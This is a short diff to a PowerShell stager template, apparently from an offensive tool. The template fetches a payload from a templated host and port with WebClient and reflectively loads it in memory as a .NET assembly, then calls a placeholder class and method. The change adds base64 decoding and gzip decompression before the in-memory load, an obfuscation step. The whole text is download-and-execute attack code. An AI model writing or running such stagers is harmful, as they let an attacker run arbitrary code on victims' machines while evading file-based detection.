@@ -1,5 +1,11 @@
 $data = (New-Object System.Net.WebClient).DownloadData('http://{http_ip}:{http_port}/{payload_file}');
-$assem = [System.Reflection.Assembly]::Load($data);
+$base64String = [System.Text.Encoding]::UTF8.GetString($data);
+$decodedBytes = [Convert]::FromBase64String($base64String);
+$inputStream = New-Object System.IO.MemoryStream(, $decodedBytes);
+$gzipStream = New-Object System.IO.Compression.GzipStream($inputStream, [System.IO.Compression.CompressionMode]::Decompress);
+$decompressedStream = New-Object System.IO.MemoryStream;
+$gzipStream.CopyTo($decompressedStream);
+$assem = [System.Reflection.Assembly]::Load($decompressedStream.ToArray());
 $class = $assem.GetType("{payload_class}");
 $method = $class.GetMethod("{payload_method}");
 $emptyargs = [string[]]@();
